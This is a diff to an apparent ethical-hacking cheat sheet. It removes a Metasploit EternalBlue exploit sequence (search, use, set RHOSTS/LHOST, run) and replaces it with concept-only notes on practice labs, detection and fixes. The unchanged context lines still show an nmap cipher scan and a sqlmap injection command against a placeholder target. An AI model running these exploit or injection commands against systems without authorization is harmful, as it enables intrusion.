@@ -59,14 +59,10 @@ nmap --script ssl-enum-ciphers -p 443 target.com
 
 ```bash
 # Metasploit basics
-msfconsole
-search type:exploit name:eternalblue
-use exploit/windows/smb/ms17_010_eternalblue
-show options
-set RHOSTS target-ip
-set LHOST your-ip
-check          # Test if vulnerable (no exploitation)
-run            # ONLY on systems you have permission to test
+# Concept only — see Ethical Hacking › Intermediate › Metasploit Framework.
+# Practise on TryHackMe / Hack The Box rooms or your own lab VM.
+# Detect: unusual outbound connections, odd child processes.
+# Fix: egress filtering, least privilege, patching.
 
 # SQL Injection with sqlmap (only on authorized targets)
 sqlmap -u "http://target.com/page?id=1" --batch --level=1
